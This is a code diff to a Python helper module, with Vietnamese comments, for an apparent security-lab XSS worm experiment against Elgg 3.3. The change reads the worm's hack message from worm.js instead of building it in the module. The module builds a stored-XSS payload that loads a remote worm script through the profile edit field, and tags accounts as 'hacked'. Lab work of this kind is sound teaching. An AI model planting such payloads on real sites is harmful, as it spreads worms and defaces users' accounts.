@@ -3,7 +3,7 @@
 """Cấu hình và tiện ích HTTP dùng chung cho module `experiments/worm_live`.
 
 Một nguồn sự thật duy nhất là `worm_payload/worm.js`: các hằng LAB_HOST,
-ATTACKER_GUID, MSV, WORM_URL được đọc trực tiếp từ file đó, nhờ vậy chỉ cần
+ATTACKER_GUID, HACK_MSG, WORM_URL được đọc trực tiếp từ file đó, nhờ vậy chỉ cần
 sửa worm.js là bộ tool bám theo.
 
 Không lưu mật khẩu trong file: mật khẩu lab lấy từ biến môi trường
@@ -34,14 +34,31 @@ def _read_js_const(name):
     return match.group(1) if match.group(1) is not None else int(match.group(2))
 
 
+def _read_hack_msg():
+    """Đọc HACK_MSG từ worm.js.
+
+    Hỗ trợ cả dạng chuỗi cố định (`var HACK_MSG = "..."`) và dạng nối với MSV
+    (`var HACK_MSG = "..." + MSV`), để bộ tool không phụ thuộc vào việc worm.js
+    còn hằng MSV hay không.
+    """
+    text = WORM_JS.read_text(encoding="utf-8")
+    literal = re.search(r'var\s+HACK_MSG\s*=\s*"((?:[^"\\]|\\.)*)"\s*;', text)
+    if literal:
+        return literal.group(1).replace('\\"', '"').replace("\\\\", "\\")
+    concat = re.search(r'var\s+HACK_MSG\s*=\s*"([^"]*)"\s*\+\s*MSV\s*;', text)
+    msv = re.search(r'var\s+MSV\s*=\s*"([^"]*)"\s*;', text)
+    if concat and msv:
+        return concat.group(1) + msv.group(1)
+    raise RuntimeError("Không đọc được HACK_MSG trong %s" % WORM_JS)
+
+
 LAB_HOST = _read_js_const("LAB_HOST")
 ATTACKER_GUID = int(_read_js_const("ATTACKER_GUID"))
-MSV = _read_js_const("MSV")
 WORM_URL = _read_js_const("WORM_URL")
 
 # Elgg 3.3 dùng đúng tên trường này trong action profile/edit.
 PAYLOAD = '<script src="%s"></script>' % WORM_URL
-HACK_MSG = "Tài khoản này đã bị Hack bởi %s" % MSV
+HACK_MSG = _read_hack_msg()
 
 ACCOUNT_BY_GUID = {
     49: "lab_admin",
